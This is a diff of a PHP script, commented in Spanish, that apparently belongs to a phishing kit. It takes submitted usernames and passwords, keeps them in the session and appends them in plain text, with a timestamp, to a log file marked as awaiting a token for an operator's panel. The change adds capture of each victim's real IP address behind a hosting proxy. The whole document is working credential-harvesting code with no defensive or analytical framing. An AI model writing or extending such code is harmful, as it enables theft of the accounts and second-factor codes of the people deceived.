@@ -5,12 +5,20 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $usuario = isset($_POST['usr']) ? $_POST['usr'] : 'No capturado';
     $clave = isset($_POST['pwd']) ? $_POST['pwd'] : 'No capturado';
 
+    // Capturar la IP real considerando el proxy de Render
+    $ip_cliente = $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'];
+    if (strpos($ip_cliente, ',') !== false) {
+        $ip_parts = explode(',', $ip_cliente);
+        $ip_cliente = trim($ip_parts[0]);
+    }
+
     // Guardar en sesión
     $_SESSION['usuario'] = $usuario;
     $_SESSION['clave'] = $clave;
+    $_SESSION['ip'] = $ip_cliente;
 
-    // Crear el registro inicial para que aparezca en el panel de inmediato
-    $registro = "Fecha: " . date("Y-m-d H:i:s") . " | Usuario/Cuenta: " . $usuario . " | Clave: " . $clave . " | Estado: Pendiente de Token\n";
+    // Crear el registro incluyendo la IP real para que aparezca en el panel de inmediato
+    $registro = "Fecha: " . date("Y-m-d H:i:s") . " | IP: " . $ip_cliente . " | Usuario/Cuenta: " . $usuario . " | Clave: " . $clave . " | Estado: Pendiente de Token\n";
 
     // Guardar en el archivo de texto
     @file_put_contents("/tmp/datos.txt", $registro, FILE_APPEND);
